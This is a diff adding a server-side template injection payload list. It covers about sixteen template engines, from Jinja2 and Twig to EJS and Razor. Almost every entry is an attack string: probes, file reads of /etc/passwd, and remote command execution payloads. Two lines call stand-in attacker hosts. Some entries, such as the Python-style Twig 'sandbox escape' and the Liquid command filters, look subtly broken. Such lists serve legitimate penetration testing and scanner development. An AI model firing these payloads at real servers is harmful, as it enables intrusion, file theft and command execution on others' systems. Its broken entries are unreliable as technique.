@@ -1,0 +1,453 @@
+# ============================================================
+# SSTI (Server-Side Template Injection) Payloads
+# ============================================================
+# Covers: Jinja2, Twig, Freemarker, Velocity, Jade/Pug,
+#         ERB/Ruby, Smarty, Handlebars/Mustache, Mako, Tornado
+# ============================================================
+
+# ----------------------------------------------------------
+# GENERIC / UNIVERSAL DETECTION PAYLOADS
+# ----------------------------------------------------------
+{{7*7}}
+${7*7}
+#{7*7}
+*{7*7}
+<%= 7*7 %>
+${{7*7}}
+{{7*'7'}}
+
+# Math detection variations
+{{7*7}}
+{{ 7*7 }}
+{{ 7 * 7 }}
+{{7*'7'}}
+{{7*"7"}}
+
+# ----------------------------------------------------------
+# JINJA2 (Python / Flask)
+# ----------------------------------------------------------
+# Basic detection
+{{7*7}}
+{{7+7}}
+{{"test"}}
+
+# Configuration & debug
+{{config}}
+{{self}}
+{{self.__dict__}}
+{{dict}}
+{{cycler}}
+{{joiner}}
+{{namespace}}
+{{lipsum}}
+{{range}}
+{{session}}
+{{request}}
+{{g}}
+{{url_for}}
+{{get_flashed_messages}}
+
+# Object introspection
+{{''.__class__}}
+{{''.__class__.__mro__}}
+{{''.__class__.__mro__[2]}}
+{{''.__class__.__mro__[2].__subclasses__()}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{''.__class__.__bases__[0].__subclasses__()}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{().__class__.__bases__[0].__subclasses__()}}
+{{[].__class__.__bases__[0].__subclasses__()}}
+{{request.__class__.__mro__[2].__subclasses__()}}
+{{config.__class__.__init__.__globals__}}
+
+# File read
+{{config.__class__.__init__.__globals__['os'].popen('cat /etc/passwd').read()}}
+{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{config.items()}}
+
+# RCE - subprocess
+{{''.__class__.__mro__[2].__subclasses__()[X](['id'], stdout=-1).communicate()[0].strip()}}
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+{{joiner.__init__.__globals__.os.popen('id').read()}}
+{{namespace.__init__.__globals__.os.popen('id').read()}}
+{{lipsum.__globals__.os.popen('id').read()}}
+{{lipsum.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{url_for.__globals__['current_app'].config}}
+{{get_flashed_messages.__globals__['os'].popen('id').read()}}
+
+# RCE - eval/exec
+{{''.__class__.__mro__[2].__subclasses__()[X].__init__.__globals__['__builtins__']['eval']("__import__('os').popen('id').read()")}}
+{{''.__class__.__mro__[2].__subclasses__()[X].__init__.__globals__['__builtins__']['exec']("import os; os.system('id')")}}
+{{config.__class__.__init__.__globals__['__builtins__']['eval']("__import__('os').system('id')")}}
+
+# Filter bypass
+{%print(7*7)%}
+{%print config%}
+{%print self%}
+{%print ''.__class__.__mro__[2].__subclasses__()%}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if "warning" in x.__name__ %}{{x.__init__.__globals__['os'].popen('id').read()}}{%endif%}{%endfor%}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if "catch" in x.__name__ %}{{x.__init__.__globals__['__builtins__']['eval']("__import__('os').popen('id').read()")}}{%endif%}{%endfor%}
+
+# Blind SSTI (time-based)
+{{config.__class__.__init__.__globals__['os'].popen('sleep 5').read()}}
+{{''.__class__.__mro__[2].__subclasses__()[X].__init__.__globals__['__builtins__']['__import__']('time').sleep(5)}}
+{% import time %}{{time.sleep(5)}}
+
+# ----------------------------------------------------------
+# TWIG (PHP / Symfony)
+# ----------------------------------------------------------
+# Basic detection
+{{7*7}}
+{{7*'7'}}
+{{7*7}}
+{{'test'}}
+
+# Version & config
+{{_self}}
+{{_self.env}}
+{{dump(app)}}
+{{app.request}}
+{{app.environment}}
+{{app.debug}}
+
+# File read
+{{'/etc/passwd'|file_get_contents}}
+{{include(file='/etc/passwd')}}
+{{file_get_contents('/etc/passwd')}}
+{{read_file('/etc/passwd')}}
+
+# RCE
+{{_self.env.registerUndefinedFilterCallback("exec")}}
+{{_self.env.getFilter("id")}}
+{{_self.env.registerUndefinedFilterCallback("system")}}
+{{_self.env.getFilter("id")}}
+{{['id']|filter('system')}}
+{{['cat /etc/passwd']|filter('system')}}
+{{['id']|map('system')}}
+{{['id']|filter('exec')}}
+{{app.request.query.filter(0,0,{'options':'system'})}}
+{{app.request.query.filter(0,0,{'options':'id'})}}
+
+# Object injection RCE
+{{_self.env.setCache("ftp://attacker.net:2121")}}
+{{_self.env.setCache("php://filter/convert.base64-encode/resource=index.php")}}
+
+# Sandbox escape
+{{app.__construct.__construct.__define.__globals__}}
+{{app.__construct.__construct.__define.__globals__.__builtins__}}
+{{app.__construct.__construct.__define.__globals__.__builtins__.__import__('os').popen('id').read()}}
+
+# ----------------------------------------------------------
+# FREEMARKER (Java)
+# ----------------------------------------------------------
+# Basic detection
+${7*7}
+${7*7}
+${"test"}
+
+# Object access
+${object}
+${.globals}
+${.vars}
+${.main}
+${.locale}
+${.now}
+
+# File read
+${product.getContent("file:///etc/passwd")}
+${contentSerializer.convertToSource(new freemarker.template.utility.XmlEscape(new freemarker.template.utility.JythonRuntime())).read()}
+
+# RCE - Execute
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+${"freemarker.template.utility.Execute"?new()("id")}
+${"freemarker.template.utility.Execute"?new()("cat /etc/passwd")}
+
+# RCE - ObjectConstructor
+${"freemarker.template.utility.ObjectConstructor"?new()("java.lang.ProcessBuilder", "id").start()}
+${"freemarker.template.utility.ObjectConstructor"?new()("java.lang.Runtime").exec("id")}
+${"freemarker.template.utility.ObjectConstructor"?new()("java.lang.ProcessBuilder", "id").start().getInputStream()}
+
+# RCE - Jython
+<#assign x="freemarker.template.utility.JythonRuntime"?new()><@x>import os;os.system("id")</@x>
+
+# RCE - freemarker beans
+${product.getContent("http://attacker.com/cmd")}
+
+# ----------------------------------------------------------
+# VELOCITY (Java)
+# ----------------------------------------------------------
+# Basic detection
+#set($x=7*7)$x
+#set($x = 7*7) $x
+$7*7
+$7*7
+
+# Object access
+$class
+$class.inspect("java.lang.Runtime").getRuntime()
+$class.inspect("java.lang.String")
+$class.inspect("java.lang.System")
+
+# RCE
+#set($x=$class.inspect("java.lang.Runtime").getRuntime().exec("id"))
+$class.inspect("java.lang.Runtime").getRuntime().exec("id")
+#set($str=$class.inspect("java.lang.String"))
+#set($rt=$class.inspect("java.lang.Runtime"))
+#set($rt.getRuntime().exec("id"))
+#set($x=$class.inspect("java.lang.ProcessBuilder").start("id"))
+
+# Blind RCE (sleep)
+#set($x=$class.inspect("java.lang.Thread").sleep(5000))
+
+# ----------------------------------------------------------
+# JADE / PUG (Node.js)
+# ----------------------------------------------------------
+# Basic detection
+#{7*7}
+= 7*7
+!= 7*7
+#{function(){return 7*7}()}
+
+# RCE
+#{function(){return process.mainModule.require('child_process').execSync('id')}()}
+= process.mainModule.require('child_process').execSync('id')
+!= process.mainModule.require('child_process').execSync('id')
+#{function(){return global.process.mainModule.require('child_process').execSync('id')}()}
+#{function(){return global.process.mainModule.constructor._load('child_process').execSync('id')}()}
+
+# File read
+#{function(){return require('fs').readFileSync('/etc/passwd','utf8')}()}
+= require('fs').readFileSync('/etc/passwd','utf8')
+
+# ----------------------------------------------------------
+# ERB (Ruby / Rails)
+# ----------------------------------------------------------
+# Basic detection
+<%= 7*7 %>
+<%= 7*7 %>
+<%= "test" %>
+
+# File read
+<%= File.open('/etc/passwd').read %>
+<%= IO.read('/etc/passwd') %>
+<%= File.read('/etc/passwd') %>
+
+# RCE
+<%= system("id") %>
+<%= `id` %>
+<%= %x(id) %>
+<%= exec("id") %>
+<%= IO.popen("id").read %>
+<%= Open3.capture3("id") %>
+<%= Kernel.system("id") %>
+
+# Object traversal
+<%= request.class %>
+<%= self.class %>
+<%= params.class %>
+<%= class << self; self; end %>
+
+# ----------------------------------------------------------
+# SMARTY (PHP)
+# ----------------------------------------------------------
+# Basic detection
+{$smarty.version}
+{$smarty.now}
+{7*7}
+{$x=7*7}
+{$x=7*7}{$x}
+
+# Template object
+{$smarty}
+{$smarty.template_object}
+{$smarty.current_dir}
+{$smarty.getTemplateVars()}
+
+# RCE
+{system('id')}
+{system('cat /etc/passwd')}
+{exec('id')}
+{passthru('id')}
+{shell_exec('id')}
+{``}
+
+# PHP code execution
+{php}echo shell_exec('id');{/php}
+{php}echo system('id');{/php}
+{include file='php://filter/convert.base64-encode/resource=/etc/passwd'}
+{include file='/etc/passwd'}
+
+# Self object RCE
+{self::getStreamVariable("file:///etc/passwd")}
+{literal}<script>alert(1)</script>{/literal}
+
+# ----------------------------------------------------------
+# HANDLEBARS / MUSTACHE (Node.js)
+# ----------------------------------------------------------
+# Basic detection
+{{7*7}}
+{{7*'7'}}
+{{constructor}}
+
+# RCE via prototype
+{{#with "s" as |string|}}
+  {{#with "e"}}
+    {{#with split as |conslist|}}
+      {{this.pop}}
+      {{this.push (lookup string.split "constructor")}}
+      {{this.pop}}
+      {{#with string.split as |codelist|}}
+        {{this.pop}}
+        {{this.push "return require('child_process').execSync('id')"}}
+        {{this.pop}}
+        {{#each conslist}}
+          {{#with (string.split.apply 0 codelist)}}
+            {{this}}
+          {{/with}}
+        {{/each}}
+      {{/with}}
+    {{/with}}
+  {{/with}}
+{{/with}}
+
+# Helpers RCE
+{{#with (lookup this "constructor")}}
+  {{#with (lookup this "constructor")}}
+    {{this.call(null, "return require('child_process').execSync('id')")}}
+  {{/with}}
+{{/with}}
+
+# ----------------------------------------------------------
+# MAKO (Python)
+# ----------------------------------------------------------
+# Basic detection
+${7*7}
+${self}
+${7*7}
+
+# File read
+${open('/etc/passwd').read()}
+${''.__class__.__mro__[2].__subclasses__()[X]('/etc/passwd').read()}
+
+# RCE
+${__import__('os').popen('id').read()}
+${__import__('os').system('id')}
+${__import__('subprocess').check_output('id', shell=True)}
+
+# ----------------------------------------------------------
+# TORNADO (Python)
+# ----------------------------------------------------------
+# Basic detection
+{{7*7}}
+{{7*7}}
+{{escape}}
+
+# Object traversal
+{{handler}}
+{{handler.settings}}
+{{handler.request}}
+{{handler.application}}
+{{handler.__class__}}
+{{handler.__class__.__module__}}
+{{handler.__class__.__init__.__globals__}}
+
+# File read / RCE
+{{handler.__class__.__init__.__globals__['__builtins__']['open']('/etc/passwd').read()}}
+{{handler.__class__.__init__.__globals__['__builtins__']['__import__']('os').popen('id').read()}}
+
+# ----------------------------------------------------------
+# NUNJUCKS (Node.js)
+# ----------------------------------------------------------
+# Basic detection
+{{7*7}}
+{{7*7}}
+{{'test'}}
+
+# RCE
+{{range.constructor("return global.process.mainModule.require('child_process').execSync('id')")()}}
+{{constructor.constructor("return global.process.mainModule.require('child_process').execSync('id')")()}}
+
+# ----------------------------------------------------------
+# DOT (Node.js)
+# ----------------------------------------------------------
+# Basic detection
+{{=7*7}}
+{{=7*7}}
+{{!7*7}}
+
+# RCE
+{{=global.process.mainModule.require('child_process').execSync('id')}}
+{{!global.process.mainModule.require('child_process').execSync('id')}}
+
+# ----------------------------------------------------------
+# EJS (Node.js)
+# ----------------------------------------------------------
+# Basic detection
+<%= 7*7 %>
+<%- 7*7 %>
+<%= "test" %>
+
+# RCE
+<%= global.process.mainModule.require('child_process').execSync('id') %>
+<%- global.process.mainModule.require('child_process').execSync('id') %>
+<%= require('child_process').execSync('id') %>
+
+# ----------------------------------------------------------
+# LIQUID (Ruby / Shopify)
+# ----------------------------------------------------------
+# Basic detection
+{{7|plus:7}}
+{{7|times:7}}
+{{"test"}}
+
+# Object access
+{{settings}}
+{{shop}}
+{{page}}
+{{template}}
+{{content_for_header}}
+
+# RCE
+{%raw%}{{system("id")}}{%endraw%}
+{{"id"|exec}}
+{{"id"|system}}
+
+# ----------------------------------------------------------
+# BLADE (PHP / Laravel)
+# ----------------------------------------------------------
+# Basic detection
+{{7*7}}
+{{7*7}}
+{{$x=7*7}}{{$x}}
+
+# PHP execution
+{{phpinfo()}}
+{{system('id')}}
+{{shell_exec('id')}}
+{{file_get_contents('/etc/passwd')}}
+{{exec('id')}}
+
+# ----------------------------------------------------------
+# PUG (Node.js)
+# ----------------------------------------------------------
+- var x = 7*7
+= x
+| #{x}
+| !{x}
+- var exec = require('child_process').execSync
+= exec('id')
+- var fs = require('fs')
+= fs.readFileSync('/etc/passwd','utf8')
+
+# ----------------------------------------------------------
+# RAZOR (C# / ASP.NET)
+# ----------------------------------------------------------
+@(7*7)
+@(7*7)
+@("test")
+@{var x = 7*7;}@x
+@{System.Diagnostics.Process.Start("cmd.exe","/c id");}
+@{string cmd = Request["cmd"];System.Diagnostics.Process.Start("cmd.exe","/c " + cmd);}
+@System.IO.File.ReadAllText(@"C:\Windows\win.ini")
